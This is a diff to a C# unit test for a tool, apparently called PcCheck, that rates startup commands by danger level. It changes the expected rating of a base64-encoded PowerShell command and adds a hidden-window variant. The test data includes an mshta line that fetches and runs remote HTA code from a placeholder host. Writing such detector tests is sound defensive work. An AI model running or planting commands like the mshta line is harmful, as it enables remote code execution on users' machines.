@@ -182,7 +182,8 @@ namespace PcCheck.Tests
 
         [Theory]
         [InlineData("mshta https://a.example/x.hta", Level.Danger)]
-        [InlineData("-enc RwBlAHQALQBDAGgAaQBsAGQASQB0AGUAbQAgAEMAOgAvAFcAaQBuAGQAbwB3AHMA", Level.Warning)]
+        [InlineData("-enc RwBlAHQALQBDAGgAaQBsAGQASQB0AGUAbQAgAEMAOgAvAFcAaQBuAGQAbwB3AHMA", Level.Ok)]
+        [InlineData("-w hidden -enc RwBlAHQALQBDAGgAaQBsAGQASQB0AGUAbQAgAEMAOgAvAFcAaQBuAGQAbwB3AHMA", Level.Warning)]
         [InlineData("-NoLogo", Level.Ok)]
         public void Command_is_judged_when_the_program_starts(string command, Level expected)
         {
